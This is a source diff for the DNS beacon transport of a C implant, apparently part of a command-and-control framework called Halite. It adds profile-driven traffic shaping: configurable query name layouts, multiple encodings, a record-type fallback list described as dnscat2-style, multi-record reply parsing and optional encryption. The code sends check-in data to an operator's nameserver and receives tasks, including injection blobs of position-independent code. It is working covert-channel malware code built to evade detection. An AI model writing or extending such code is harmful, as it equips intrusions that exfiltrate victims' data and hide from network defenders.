@@ -4,50 +4,72 @@
 #include "dns.h"
 #include "pic_api.h"
 #include "pic_alloc.h"
+#include "profile.h"
 #include "transport.h"
 #include "util.h"
+#include "wire.h"
+#include "wirecrypt.h"
 
 #include <stdio.h>
 #include <stdlib.h>
 #include <string.h>
 
 /*
- * DNS beacon transport (docs/protocol.md "Transports").
+ * DNS beacon transport (docs/protocol.md "Transports"), shaped by the
+ * malleable profile (docs/protocol.md "Malleable profiles"):
  *
  * One check-in is one DNS *exchange* against the nameserver baked into the
  * payload (cfg->host : cfg->port, typically 53):
  *
- *   query name:  <sid>.<seq>.<data labels>.<domain>
+ *   query name (legacy):  <sid>.<seq>.<data labels>.<domain>
+ *   query name (shaped):  <prefix labels>.<sid>.<seq>.<data labels>.<domain>
  *
- *   sid   4 hex chars, random per exchange (the server keys reassembly
- *         sessions by (client ip, sid))
- *   seq   decimal chunk index; "f<seq>" selects a RESPONSE chunk
- *   data  up to DNS_LABELS_PER_QUERY base32 labels of <= DNS_LABEL_MAX
- *         chars (RFC 4648 lowercase, no padding). A query whose data is
- *         short of a full chunk (or empty) is the END marker.
+ *   sid   sid_chars hex chars (4 legacy), random per exchange (the server
+ *         keys reassembly sessions by (client ip, sid))
+ *   seq   decimal chunk index; "f<seq>" selects a RESPONSE chunk,
+ *         "pu<total>" announces an upload up front
+ *   data  up to DNS_CHUNK_CUR encoded chars (label_max * labels_per_query;
+ *         189 legacy), split into <= label_max-char labels. A query whose
+ *         data is short of a full chunk (or empty) is the END marker.
  *
- * The request body is base32-encoded as one char stream and split into
- * <= 189-char chunks; the server reassembles, runs the check-in, and
- * chunks its wire response the same way. Every query is answered with a
- * TXT record: empty while the request is incomplete (doubles as the ACK),
- * then response chunks — the query that completes the request carries
- * response chunk 0 in the same reply (fast path), later chunks are fetched
- * with "f<seq>" queries until a short/empty chunk ends the response.
+ * The profile's dns section decides the name layout (prefix labels,
+ * sid_chars, label_max, labels_per_query), the envelope codec
+ * (base32/base64url/hex/netbios/netbiosu), the query QTYPE and the
+ * qtypes fallback list; a mapped profile carries the components' TLV
+ * records with no frame header (the server regenerates it). crypt.enabled
+ * wraps the whole unit in nonce||ct before encoding (both directions).
+ * With the default profile every knob holds its legacy value, so the
+ * exchange is byte-identical to the fixed contract.
+ *
+ * The request body is encoded as one char stream and split into chunks;
+ * the server reassembles, runs the check-in, and chunks its wire response
+ * the same way. Every query is answered per the resolved rtype ("same"
+ * follows the query's QTYPE): empty while the request is incomplete
+ * (doubles as the ACK), then response chunks — the query that completes
+ * the request carries response chunk 0 in the same reply (fast path),
+ * later chunks are fetched with "f<seq>" queries until a short/empty
+ * chunk ends the response. The reply parser dispatches on each record's
+ * TYPE field (TXT character-strings, CNAME/MX domain-name form, A/AAAA
+ * multi-record with a 2-byte char total, NULL generic rdata).
  *
  * Queries are sent lock-step (one at a time, ~DNS_PACING_MS apart, 2s
- * timeout, DNS_SEND_RETRIES retries); any failure fails the exchange and
- * the beacon loop retries the whole check-in after its 5s backoff.
+ * timeout, DNS_SEND_RETRIES retries); a query that keeps failing walks
+ * the qtypes fallback list (dnscat2-style) before giving up, and any
+ * ultimate failure fails the exchange — the beacon loop retries the whole
+ * check-in after its 5s backoff.
  */
 
 /* ---- wire limits (must match server/src/dns.cr) ---- */
-#define DNS_LABEL_MAX        63                        /* per label, chars */
-#define DNS_LABELS_PER_QUERY 3                         /* per query, labels */
-#define DNS_CHUNK_MAX        (DNS_LABEL_MAX * DNS_LABELS_PER_QUERY) /* 189 */
+#define DNS_LABEL_MAX_CUR HALITE_PROFILE_DNS_LABEL_MAX /* profile-shaped, 1-63 */
+#define DNS_LPB_CUR       HALITE_PROFILE_DNS_LABELS_PER_QUERY
+#define DNS_CHUNK_CUR     (DNS_LABEL_MAX_CUR * DNS_LPB_CUR) /* chars per query */
+#define DNS_SID_CUR       HALITE_PROFILE_DNS_SID_CHARS
+#define DNS_ENC_CUR       HALITE_PROFILE_DNS_ENCODING /* PROFILE_ENC_* */
 #define DNS_MAX_REQUEST      8192   /* raw request body bytes, one exchange */
-/* Raw response body cap for one exchange. Sized so the largest dispatched
+/* Raw response-body cap for one exchange. Sized so the largest dispatched
  * task fits a SINGLE exchange: an inject task carries the whole PIC blob
  * (~60 KB) as one raw TK_DATA record. The fetch phase streams any size in
- * DNS_CHUNK_MAX chunks anyway - the cap only bounds what one exchange may
+ * DNS_CHUNK_CUR chunks anyway - the cap only bounds what one exchange may
  * accumulate (memory + query count). Keep in sync with server/src/dns.cr. */
 #define DNS_MAX_RESPONSE     (128 * 1024)
 #define DNS_QUERY_TIMEOUT_MS 2000
@@ -60,72 +82,84 @@
  * delivery would spend most of its time sleeping. */
 #define DNS_FETCH_PACING_MS  5
 
-/* Char-stream capacity for a raw cap: ceil(cap*8/5) chars + slack. */
-#define DNS_STREAM_CAP(raw) (((raw) * 8 / 5) + 16)
+/* The profile's prefix labels get static storage so they can be indexed
+ * (a bare {"a","b"}[0] is not valid C); every indexing site is guarded by
+ * its COUNT. */
+static const char *const g_profile_dns_prefixes[] = HALITE_PROFILE_DNS_PREFIXES;
 
-static const char B32_ALPHABET[] = "abcdefghijklmnopqrstuvwxyz234567";
+/* Char-stream capacity for a raw cap under *encoding* (chars per raw
+ * byte: base32 8/5, base64url 4/3, hex/netbios* 2), with slack. */
+#define DNS_STREAM_CAP(enc, raw)                                        \
+    ((enc) == PROFILE_ENC_HEX || (enc) == PROFILE_ENC_NETBIOS ||       \
+     (enc) == PROFILE_ENC_NETBIOSU ? ((raw) * 2 + 16)                  \
+     : (enc) == PROFILE_ENC_BASE64URL ? ((raw) * 4 / 3 + 16)           \
+     : ((raw) * 8 / 5 + 16))
 
-/* ---- base32 codec (RFC 4648, lowercase, unpadded) ---- */
-
-/* Encodes len bytes; dst needs DNS_STREAM_CAP(len) bytes. Returns char
- * count (NUL-terminates dst). */
-static size_t b32_encode(const unsigned char *src, size_t len, char *dst)
+/* The encoded char count for *raw* bytes under *encoding* (the inverse
+ * of the codec's output size; used for response progress estimates). */
+static size_t dns_encoded_len(int encoding, size_t raw)
 {
-    size_t o = 0;
-    unsigned int bitbuf = 0;
-    int bitcount = 0;
-    for (size_t i = 0; i < len; i++) {
-        bitbuf = (bitbuf << 8) | src[i];
-        bitcount += 8;
-        while (bitcount >= 5) {
-            dst[o++] = B32_ALPHABET[(bitbuf >> (bitcount - 5)) & 0x1F];
-            bitcount -= 5;
-        }
+    switch (encoding) {
+    case PROFILE_ENC_BASE32:
+        return raw * 8 / 5 + (((raw * 8) % 5) ? 1 : 0);
+    case PROFILE_ENC_BASE64URL:
+        /* Unpadded URL-safe base64: ceil(raw * 4 / 3) chars. */
+        return (raw * 4 + 2) / 3;
+    case PROFILE_ENC_HEX:
+    case PROFILE_ENC_NETBIOS:
+    case PROFILE_ENC_NETBIOSU:
+        return raw * 2;
+    default:
+        return raw;
     }
-    if (bitcount > 0) {
-        dst[o++] = B32_ALPHABET[(bitbuf << (5 - bitcount)) & 0x1F];
-    }
-    dst[o] = '\0';
-    return o;
 }
 
-static int b32_val(char c)
+/* ---- DNS record types (the profile names them, the wire carries numbers) ---- */
+
+static unsigned dns_qtype_code(const char *name)
 {
-    if (c >= 'a' && c <= 'z') {
-        return c - 'a';
+    if (strcmp(name, "A") == 0) {
+        return 1;
     }
-    if (c >= 'A' && c <= 'Z') {
-        return c - 'A';
+    if (strcmp(name, "CNAME") == 0) {
+        return 5;
     }
-    if (c >= '2' && c <= '7') {
-        return c - '2' + 26;
+    if (strcmp(name, "NULL") == 0) {
+        return 10;
     }
-    return 0; /* be lenient on the wire: unknown chars decode as 'a' */
+    if (strcmp(name, "MX") == 0) {
+        return 15;
+    }
+    if (strcmp(name, "AAAA") == 0) {
+        return 28;
+    }
+    return 16; /* TXT (the default and the legacy shape) */
 }
 
-/* Decodes chars base32 chars; returns a malloc'd buffer (NUL-terminated),
- * sets *out_len. The trailing partial 5-bit group is zero-padded/dropped,
- * so chunk boundaries may fall mid-group. NULL on allocation failure. */
-static unsigned char *b32_decode(const char *src, size_t chars, size_t *out_len)
+/* The profile's QTYPE fallback list (dnscat2-style): when a query keeps
+ * timing out on one record type, the exchange advances to the next and
+ * retries the SAME chunk. Static storage so the list is indexable (a
+ * bare {"a","b"}[0] is not valid C); every site is guarded by COUNT. */
+static const char *const g_profile_dns_qtypes[] = HALITE_PROFILE_DNS_QTYPES;
+
+/* Fills *codes* with the exchange's QTYPE candidates: the primary qtype
+ * first, then the deduplicated fallback list. Returns the candidate
+ * count (1..9; cap is 9). */
+static size_t dns_qtype_candidates(unsigned *codes, size_t cap)
 {
-    unsigned char *out = xmalloc(chars + 1); /* chars*5 bits -> < chars bytes */
-    if (!out) {
-        return NULL;
-    }
-    size_t o = 0;
-    unsigned int bitbuf = 0;
-    int bitcount = 0;
-    for (size_t i = 0; i < chars; i++) {
-        bitbuf = (bitbuf << 5) | (unsigned)b32_val(src[i]);
-        bitcount += 5;
-        if (bitcount >= 8) {
-            out[o++] = (unsigned char)((bitbuf >> (bitcount - 8)) & 0xFF);
-            bitcount -= 8;
+    size_t n = 0;
+    codes[n++] = dns_qtype_code(HALITE_PROFILE_DNS_QTYPE);
+    for (int i = 0; i < HALITE_PROFILE_DNS_QTYPE_COUNT && n < cap; i++) {
+        unsigned code = dns_qtype_code(g_profile_dns_qtypes[i]);
+        int dup = 0;
+        for (size_t j = 0; j < n; j++) {
+            dup |= (codes[j] == code);
+        }
+        if (!dup) {
+            codes[n++] = code;
         }
     }
-    out[o] = '\0';
-    *out_len = o;
-    return out;
+    return n;
 }
 
 /* ---- DNS wire format ---- */
@@ -144,16 +178,18 @@ static int qname_label(unsigned char *buf, size_t cap, size_t *pos,
 }
 
 /*
- * Builds a query datagram: <sid>.<seq>[.<data labels>].<domain>, QTYPE=TXT.
- * data is data_len chars (a chunk slice of the stream, <= DNS_CHUNK_MAX) or
- * NULL/0 (fetch / end-marker query); it is split into <= DNS_LABEL_MAX-char
- * labels. data_len is passed explicitly — the stream buffer is not
+ * Builds a query datagram:
+ * [<prefix labels>.]<sid>.<seq>[.<data labels>].<domain>, QTYPE=qtype_code.
+ * data is data_len chars (a chunk slice of the stream, <= DNS_CHUNK_CUR)
+ * or NULL/0 (fetch / end-marker query); it is split into <=
+ * DNS_LABEL_MAX_CUR-char labels. sid "" (sid_chars 0) carries no sid
+ * label. data_len is passed explicitly — the stream buffer is not
  * NUL-terminated at the chunk boundary. tid identifies the exchange.
  */
 static int build_query(const char *sid, const char *seq_label,
                        const char *data, size_t data_len, const char *domain,
-                       unsigned short tid, unsigned char *out, size_t cap,
-                       size_t *out_len)
+                       unsigned qtype_code, unsigned short tid,
+                       unsigned char *out, size_t cap, size_t *out_len)
 {
     if (cap < 16) {
         return -1;
@@ -167,7 +203,14 @@ static int build_query(const char *sid, const char *seq_label,
     out[5] = 0x01;
 
     size_t pos = 12;
-    if (qname_label(out, cap, &pos, sid, strlen(sid)) != 0) {
+    /* Fixed prefix labels first (the shaped layout). */
+    for (int i = 0; i < HALITE_PROFILE_DNS_PREFIX_COUNT; i++) {
+        const char *p = g_profile_dns_prefixes[i];
+        if (p && p[0] && qname_label(out, cap, &pos, p, strlen(p)) != 0) {
+            return -1;
+        }
+    }
+    if (sid[0] && qname_label(out, cap, &pos, sid, strlen(sid)) != 0) {
         return -1;
     }
     if (qname_label(out, cap, &pos, seq_label, strlen(seq_label)) != 0) {
@@ -177,7 +220,7 @@ static int build_query(const char *sid, const char *seq_label,
         size_t left = data_len;
         size_t off = 0;
         while (left > 0) {
-            size_t take = left > DNS_LABEL_MAX ? DNS_LABEL_MAX : left;
+            size_t take = left > DNS_LABEL_MAX_CUR ? DNS_LABEL_MAX_CUR : left;
             if (qname_label(out, cap, &pos, data + off, take) != 0) {
                 return -1;
             }
@@ -196,8 +239,8 @@ static int build_query(const char *sid, const char *seq_label,
         p = dot ? dot + 1 : p + len;
     }
     out[pos++] = 0x00; /* root label */
-    out[pos++] = 0x00; /* QTYPE=TXT */
-    out[pos++] = 0x10;
+    out[pos++] = (unsigned char)(qtype_code >> 8);
+    out[pos++] = (unsigned char)(qtype_code & 0xFF);
     out[pos++] = 0x00; /* QCLASS=IN */
     out[pos++] = 0x01;
     *out_len = pos;
@@ -223,14 +266,37 @@ static size_t skip_name(const unsigned char *msg, size_t len, size_t pos)
     }
 }
 
+/* Appends up to cap-1-total chars from *src* into out, leaving room for
+ * the NUL. Returns the appended count. */
+static size_t parse_append(char *out, size_t total, const unsigned char *src,
+                           size_t avail, size_t cap)
+{
+    size_t room = total + 1 < cap ? cap - 1 - total : 0;
+    size_t take = avail < room ? avail : room;
+    if (take) {
+        memcpy(out + total, src, take);
+    }
+    return take;
+}
+
 /*
- * Extracts the first TXT answer's character string from a response
- * datagram into out (NUL-terminated, truncated to cap-1). Returns the
- * char count, 0 for an empty TXT (ACK / end marker), -1 when the
- * datagram is not a matching response.
+ * Extracts the answer chars from a response datagram into out
+ * (NUL-terminated, truncated to cap-1). Returns the char count, 0 for an
+ * empty reply (ACK / end marker: ANCOUNT=0 or an empty TXT record), -1
+ * when the datagram is not a matching response.
+ *
+ * Each answer record dispatches on its TYPE field (docs/protocol.md
+ * "Malleable profiles" — DNS shaping):
+ *   TXT    one or more character-strings, concatenated
+ *   CNAME  domain-name form (labels rejoined); MX skips its 2-byte pref
+ *   A      multi-record: record 0's rdata starts with a 2-byte BE total
+ *          char count, then chars; later records carry chars verbatim;
+ *          the accumulation is truncated to the total (zero padding)
+ *   AAAA   the A layout at 16-byte record width
+ *   NULL   generic rdata: the chars verbatim
  */
-static int parse_response_txt(const unsigned char *msg, size_t len,
-                              unsigned short tid, char *out, size_t cap)
+static int parse_response(const unsigned char *msg, size_t len,
+                          unsigned short tid, char *out, size_t cap)
 {
     if (len < 12) {
         return -1;
@@ -244,8 +310,12 @@ static int parse_response_txt(const unsigned char *msg, size_t len,
     }
     unsigned qd = ((unsigned)msg[4] << 8) | msg[5];
     unsigned an = ((unsigned)msg[6] << 8) | msg[7];
-    if (qd != 1 || an < 1) {
+    if (qd != 1) {
         return -1;
+    }
+    if (an == 0) {
+        out[0] = '\0';
+        return 0; /* empty reply: ACK (request phase) / end (fetch) */
     }
 
     size_t pos = skip_name(msg, len, 12); /* question qname */
@@ -256,36 +326,92 @@ static int parse_response_txt(const unsigned char *msg, size_t len,
     if (pos + 10 > len) {
         return -1;
     }
-    pos = skip_name(msg, len, pos); /* answer name (pointer) */
-    if (pos == (size_t)-1) {
-        return -1;
-    }
-    pos += 4;  /* TYPE + CLASS */
-    pos += 4;  /* TTL */
-    if (pos + 2 > len) {
-        return -1;
-    }
-    unsigned rdlen = ((unsigned)msg[pos] << 8) | msg[pos + 1];
-    pos += 2;
-    if (pos + rdlen > len) {
-        return -1;
-    }
 
-    /* RDATA is a single character-string: [len][chars...]. */
-    if (rdlen == 0) {
-        out[0] = '\0';
-        return 0;
+    size_t total = 0;
+    long declared_total = -1; /* A/AAAA record 0's 2-byte char total */
+    for (unsigned rec = 0; rec < an; rec++) {
+        pos = skip_name(msg, len, pos); /* answer name (pointer) */
+        if (pos == (size_t)-1) {
+            return -1;
+        }
+        unsigned rtype = ((unsigned)msg[pos] << 8) | msg[pos + 1];
+        pos += 4;  /* TYPE + CLASS */
+        pos += 4;  /* TTL */
+        if (pos + 2 > len) {
+            return -1;
+        }
+        unsigned rdlen = ((unsigned)msg[pos] << 8) | msg[pos + 1];
+        pos += 2;
+        if (pos + rdlen > len) {
+            return -1;
+        }
+        const unsigned char *rd = msg + pos;
+        pos += rdlen;
+
+        switch (rtype) {
+        case 16: { /* TXT: one or more character-strings */
+            size_t ro = 0;
+            while (ro < rdlen) {
+                unsigned slen = rd[ro++];
+                if (slen > rdlen - ro) {
+                    slen = (unsigned)(rdlen - ro); /* malformed: clamp */
+                }
+                total += parse_append(out, total, rd + ro, slen, cap);
+                ro += slen;
+            }
+            break;
+        }
+        case 5:  /* CNAME */
+        case 15: { /* MX: domain-name form, optional 2-byte preference */
+            size_t ro = (rtype == 15 && rdlen >= 2) ? 2 : 0;
+            while (ro < rdlen) {
+                unsigned l = rd[ro++];
+                if (l == 0) {
+                    break; /* root label */
+                }
+                if ((l & 0xC0) != 0) {
+                    ro += 1; /* compression pointer (never emitted in rdata) */
+                    break;
+                }
+                if (l > rdlen - ro) {
+                    l = (unsigned)(rdlen - ro);
+                }
+                total += parse_append(out, total, rd + ro, l, cap);
+                ro += l;
+            }
+            break;
+        }
+        case 1:  /* A */
+        case 28: { /* AAAA */
+            size_t width = (rtype == 1) ? 4 : 16;
+            size_t coff = (rec == 0) ? 2 : 0; /* record 0: total first */
+            if (rdlen < coff) {
+                break; /* malformed */
+            }
+            if (rec == 0 && rdlen >= 2) {
+                declared_total = ((long)rd[0] << 8) | (long)rd[1];
+            }
+            size_t cap_chars = width - coff;
+            size_t avail = rdlen - coff;
+            if (avail > cap_chars) {
+                avail = cap_chars;
+            }
+            total += parse_append(out, total, rd + coff, avail, cap);
+            break;
+        }
+        case 10: /* NULL: generic rdata, the chars verbatim */
+            total += parse_append(out, total, rd, rdlen, cap);
+            break;
+        default:
+            break; /* unknown type: RDATA already skipped */
+        }
     }
-    size_t slen = msg[pos]; /* string length byte */
-    if ((size_t)slen + 1 > rdlen) {
-        slen = rdlen - 1;
+    /* Zero padding past the declared total is not part of the stream. */
+    if (declared_total >= 0 && (size_t)declared_total < total) {
+        total = (size_t)declared_total;
     }
-    if (slen >= cap) {
-        slen = cap - 1;
-    }
-    memcpy(out, msg + pos + 1, slen);
-    out[slen] = '\0';
-    return (int)slen;
+    out[total] = '\0';
+    return (int)total;
 }
 
 /* ---- exchange ---- */
@@ -293,15 +419,15 @@ static int parse_response_txt(const unsigned char *msg, size_t len,
 /*
  * Sends one query datagram and waits for the matching reply, retrying up
  * to DNS_SEND_RETRIES times (SO_RCVTIMEO bounds each attempt). Appends the
- * reply's TXT chars to chars_out; returns the appended count, 0 for an
- * empty reply (ACK / end marker), -1 when the retries ran out or the
- * socket failed.
+ * reply's chars to chars_out; returns the appended count, 0 for an empty
+ * reply (ACK / end marker), -1 when the retries ran out or the socket
+ * failed.
  */
 static int dns_send_query(SOCKET s, const struct sockaddr_in *srv,
                           unsigned short tid, const unsigned char *q,
                           size_t qlen, strbuf *chars_out)
 {
-    char reply[768];
+    char reply[6144]; /* one shaped chunk rides several A/AAAA records */
     for (int attempt = 0; attempt <= DNS_SEND_RETRIES; attempt++) {
         if (api.sendto(s, (const char *)q, (int)qlen, 0,
                    (const struct sockaddr *)srv, sizeof(*srv)) == SOCKET_ERROR) {
@@ -325,16 +451,16 @@ static int dns_send_query(SOCKET s, const struct sockaddr_in *srv,
                 if (err == WSAECONNRESET) {
                     continue; /* stray ICMP port-unreachable: keep waiting */
                 }
-                debug_log("dns: recvfrom failed (err=%d)", err);
+                debug_log("dns: recvfrom failed (err=%d)", api.WSAGetLastError());
                 return -1;
             }
             if (n <= 0) {
                 continue;
             }
-            char txt[DNS_CHUNK_MAX + 1];
+            char txt[DNS_CHUNK_CUR + 1];
             txt[0] = '\0';
-            int got = parse_response_txt((const unsigned char *)reply,
-                                         (size_t)n, tid, txt, sizeof(txt));
+            int got = parse_response((const unsigned char *)reply,
+                                     (size_t)n, tid, txt, sizeof(txt));
             if (got < 0) {
                 debug_log("dns: ignoring foreign datagram (%d bytes, tid "
                           "mismatch or bad format)",
@@ -342,10 +468,10 @@ static int dns_send_query(SOCKET s, const struct sockaddr_in *srv,
                 continue; /* not our exchange: keep waiting until timeout */
             }
             if (got == 0) {
-                debug_log("dns: reply parsed: empty TXT (ACK / end marker)");
-                return 0; /* empty TXT: ACK (request phase) / end (fetch) */
+                debug_log("dns: reply parsed: empty (ACK / end marker)");
+                return 0; /* empty reply: ACK (request) / end (fetch) */
             }
-            debug_log("dns: reply parsed: %d TXT chars", got);
+            debug_log("dns: reply parsed: %d chars", got);
             if (sb_append(chars_out, txt, (size_t)got) != 0) {
                 debug_log("dns: out of memory appending reply");
                 return -1;
@@ -359,7 +485,7 @@ static int dns_send_query(SOCKET s, const struct sockaddr_in *srv,
 
 /* ---- transfer progress reporting ----
  *
- * A large exchange streams in DNS_CHUNK_MAX-char packets: the request phase
+ * A large exchange streams in DNS_CHUNK_CUR-char packets: the request phase
  * uploads the check-in body (a screenshot slice, say) and the fetch phase
  * pulls the response (an inject blob, ~500 packets for the default payload).
  * Both log a throttled "k/N packets (x%)" line so the operator sees a
@@ -384,42 +510,73 @@ static int dns_progress_due(size_t done, size_t total)
 }
 
 /*
- * Derives the expected total base32 char count of the response from the
- * chars accumulated so far. Chunk 0 carries the 9-byte Halite frame header
+ * Derives the expected total char count of the response from the chars
+ * accumulated so far. Chunk 0 carries the 9-byte Halite frame header
  * (wire.h), whose u32 at offset 5 declares the body length - so the whole
- * frame is WIRE_HEADER_LEN + body_len bytes and base32-encodes to a known
- * char count. That lets the fetch phase report real "k/N packets" progress
- * even though the server decides the response length. Returns 0 while fewer
- * than 15 chars have arrived (too few to decode the header) or the prefix
- * does not look like a frame; callers treat that as "total unknown".
+ * frame is WIRE_HEADER_LEN + body_len bytes and encodes to a known char
+ * count. That lets the fetch phase report real "k/N packets" progress even
+ * though the server decides the response length. Decoding is
+ * encoding/crypt-aware (the header rides inside the ciphertext when the
+ * profile enables crypt). Returns 0 while fewer than 15 chars have arrived
+ * (too few to decode the header) or the prefix does not look like a
+ * frame; callers treat that as "total unknown".
  */
 static size_t dns_response_total_chars(const strbuf *resp_stream)
 {
-    /* A 9-byte header is 72 bits; base32 carries 5 bits per char, so 15
-     * chars is the minimum that decodes all of it. */
     if (!resp_stream->data || resp_stream->len < 15) {
         return 0;
     }
-    size_t n = resp_stream->len < DNS_CHUNK_MAX ? resp_stream->len
-                                                : DNS_CHUNK_MAX;
+    size_t n = resp_stream->len < DNS_CHUNK_CUR ? resp_stream->len
+                                                : DNS_CHUNK_CUR;
+    /* Strict codecs decode whole groups only: trim to the largest
+     * group-aligned prefix (base32 is lenient, every char counts). A
+     * prefix still too short to hold the header simply decodes to
+     * nothing and the next fetch retries. */
+    size_t group = DNS_ENC_CUR == PROFILE_ENC_BASE64URL
+                       ? 4
+                       : (DNS_ENC_CUR == PROFILE_ENC_HEX ||
+                              DNS_ENC_CUR == PROFILE_ENC_NETBIOS ||
+                              DNS_ENC_CUR == PROFILE_ENC_NETBIOSU)
+                           ? 2
+                           : 1;
+    n -= n % group;
     size_t out_len = 0;
-    unsigned char *dec = b32_decode(resp_stream->data, n, &out_len);
-    if (!dec || out_len < WIRE_HEADER_LEN) {
-        xfree(dec);
+    unsigned char *dec =
+        profile_decode(DNS_ENC_CUR, resp_stream->data, n, &out_len);
+    if (!dec) {
         return 0;
     }
-    size_t total = 0;
-    if (dec[0] == WIRE_MAGIC_0 && dec[1] == WIRE_MAGIC_1 &&
-        dec[2] == WIRE_MAGIC_2 && dec[3] == 1) {
-        uint32_t body_len = (uint32_t)dec[5] | ((uint32_t)dec[6] << 8) |
-                            ((uint32_t)dec[7] << 16) |
-                            ((uint32_t)dec[8] << 24);
-        size_t frame_len = WIRE_HEADER_LEN + (size_t)body_len;
-        /* Char count b32_encode would produce for frame_len bytes: 8 chars
-         * per 5-byte group, plus one for a trailing partial group. */
-        total = (frame_len * 8) / 5 + (((frame_len * 8) % 5) ? 1 : 0);
+    const uint8_t *frame = dec;
+    uint8_t *plain = NULL;
+    if (HALITE_PROFILE_CRYPT_PRESENT) {
+        const uint8_t *key;
+        profile_crypt_key(&key);
+        plain = (uint8_t *)xmalloc(out_len + 1);
+        if (!plain) {
+            xfree(dec);
+            return 0;
+        }
+        long flen = wirecrypt_decrypt(HALITE_PROFILE_CRYPT_MODE, key, dec,
+                                      out_len, plain);
+        xfree(dec);
+        if (flen < WIRE_HEADER_LEN) {
+            xfree(plain);
+            return 0; /* nonce + header not decodable yet */
+        }
+        frame = plain;
+        out_len = (size_t)flen;
     }
-    xfree(dec);
+    size_t total = 0;
+    if (out_len >= WIRE_HEADER_LEN && frame[0] == WIRE_MAGIC_0 &&
+        frame[1] == WIRE_MAGIC_1 && frame[2] == WIRE_MAGIC_2 &&
+        frame[3] == 1) {
+        uint32_t body_len = (uint32_t)frame[5] | ((uint32_t)frame[6] << 8) |
+                            ((uint32_t)frame[7] << 16) |
+                            ((uint32_t)frame[8] << 24);
+        size_t frame_len = WIRE_HEADER_LEN + (size_t)body_len;
+        total = dns_encoded_len(DNS_ENC_CUR, frame_len);
+    }
+    xfree(plain);
     return total;
 }
 
@@ -441,17 +598,58 @@ static int dns_post(const implant_config *cfg, const void *body,
      * transport has no headers); agent_key is HTTP-only. */
     (void)agent_key;
 
-    /* Encode the body into one base32 char stream. */
-    char *stream = xmalloc(DNS_STREAM_CAP(body_len));
+    /* Shape the request unit: a mapped profile carries the components'
+     * TLV records with NO frame header (the server regenerates the header
+     * at reassembly), crypt (when the profile enables it) wraps the unit
+     * in nonce||ct, then the envelope codec encodes it into one char
+     * stream. */
+    const uint8_t *unit = (const uint8_t *)body;
+    size_t unit_len = body_len;
+    uint8_t *mapped = NULL;
+    if (HALITE_PROFILE_MAPPING_PRESENT) {
+        size_t mapped_len = 0;
+        if (profile_canonical_stream((const uint8_t *)body, body_len,
+                                     &mapped, &mapped_len) != 0) {
+            debug_log("dns: mapped check-in frame malformed");
+            return -1;
+        }
+        unit = mapped;
+        unit_len = mapped_len;
+    }
+    uint8_t *blob = NULL;
+    if (HALITE_PROFILE_CRYPT_PRESENT) {
+        const uint8_t *key;
+        profile_crypt_key(&key);
+        blob = (uint8_t *)xmalloc(unit_len + WIRECRYPT_NONCE_LEN);
+        if (!blob) {
+            debug_log("dns: out of memory crypting check-in frame");
+            xfree(mapped);
+            return -1;
+        }
+        long total = wirecrypt_encrypt(HALITE_PROFILE_CRYPT_MODE, key,
+                                       unit, unit_len, blob);
+        if (total < 0) {
+            xfree(blob);
+            xfree(mapped);
+            debug_log("dns: crypt failed");
+            return -1;
+        }
+        unit = blob;
+        unit_len = (size_t)total;
+    }
+    size_t stream_len = 0;
+    char *stream =
+        profile_encode(DNS_ENC_CUR, unit, unit_len, &stream_len);
+    xfree(blob);
+    xfree(mapped);
     if (!stream) {
         debug_log("dns: out of memory encoding check-in body");
         return -1;
     }
-    size_t stream_len = b32_encode(body, body_len, stream);
-    debug_log("dns: check-in body %lu raw bytes -> %lu base32 chars (%lu "
+    debug_log("dns: check-in body %lu raw bytes -> %lu encoded chars (%lu "
               "request queries incl. marker)",
               (unsigned long)body_len, (unsigned long)stream_len,
-              (unsigned long)(stream_len / DNS_CHUNK_MAX + 1));
+              (unsigned long)(stream_len / DNS_CHUNK_CUR + 1));
 
     /* One UDP socket per exchange, bound to an ephemeral port: the source
      * stays stable for the whole exchange (the server correlates sessions
@@ -476,15 +674,29 @@ static int dns_post(const implant_config *cfg, const void *body,
     api.setsockopt(s, SOL_SOCKET, SO_RCVTIMEO, (const char *)&timeout,
                sizeof(timeout));
 
-    size_t resp_char_cap = DNS_STREAM_CAP(DNS_MAX_RESPONSE);
+    size_t resp_char_cap = DNS_STREAM_CAP(DNS_ENC_CUR, DNS_MAX_RESPONSE);
     strbuf resp_stream;
     sb_init(&resp_stream);
 
     unsigned short tid = (unsigned short)(rand() & 0xFFFF);
-    char sid[5];
-    snprintf(sid, sizeof(sid), "%04x", rand() & 0xFFFF);
-    debug_log("dns: exchange start -> %s:%d zone %s (sid=%s tid=%04x)",
-              cfg->host, cfg->port, cfg->dns_domain, sid, tid);
+    /* sid_chars hex chars, random per exchange (sid_chars 0: no sid
+     * label - the shaped layout simply omits it). */
+    char sid[DNS_SID_CUR + 1];
+    for (int i = 0; i < DNS_SID_CUR; i++) {
+        sid[i] = "0123456789abcdef"[rand() & 0xF];
+    }
+    sid[DNS_SID_CUR] = '\0';
+    /* QTYPE candidates: the primary qtype, then the profile's fallback
+     * list. `active` tracks the candidate the exchange last succeeded
+     * on; a failing query walks the list (wrapping) until one gets a
+     * reply, so a blocked record type costs at most one query per
+     * candidate before the exchange moves on. */
+    unsigned qtype_codes[9];
+    size_t qtype_count = dns_qtype_candidates(qtype_codes, 9);
+    size_t active = 0;
+    debug_log("dns: exchange start -> %s:%d zone %s (sid=%s tid=%04x qtype=%u%s)",
+              cfg->host, cfg->port, cfg->dns_domain, sid, tid, qtype_codes[0],
+              qtype_count > 1 ? " (+fallbacks)" : "");
 
     int rc = 0; /* flips to -1 on any exchange failure below */
     int fetch_from = 0; /* next RESPONSE chunk index to fetch */
@@ -496,7 +708,7 @@ static int dns_post(const implant_config *cfg, const void *body,
      * n_queries = full chunks + 1 short/empty end marker (an exactly-full
      * last chunk would leave the server guessing, so a trailing empty
      * query is always sent). */
-    size_t n_queries = stream_len / DNS_CHUNK_MAX + 1;
+    size_t n_queries = stream_len / DNS_CHUNK_CUR + 1;
 
     /* Announce the upload packet total to the server (a "pu<total>" query
      * carrying the agent id in its data label) so it can stream live
@@ -505,12 +717,13 @@ static int dns_post(const implant_config *cfg, const void *body,
      * debug output. Best effort: a lost announcement only costs the
      * clients their upload progress lines, never the check-in itself. */
     if (n_queries >= DNS_PROGRESS_MIN && cfg->agent_id[0] != '\0') {
-        unsigned char q[512];
+        unsigned char q[2048];
         size_t qlen = 0;
         char pseq[24];
         snprintf(pseq, sizeof(pseq), "pu%lu", (unsigned long)n_queries);
         if (build_query(sid, pseq, cfg->agent_id, strlen(cfg->agent_id),
-                        cfg->dns_domain, tid, q, sizeof(q), &qlen) == 0) {
+                        cfg->dns_domain, qtype_codes[0], tid, q, sizeof(q),
+                        &qlen) == 0) {
             strbuf pacc;
             sb_init(&pacc);
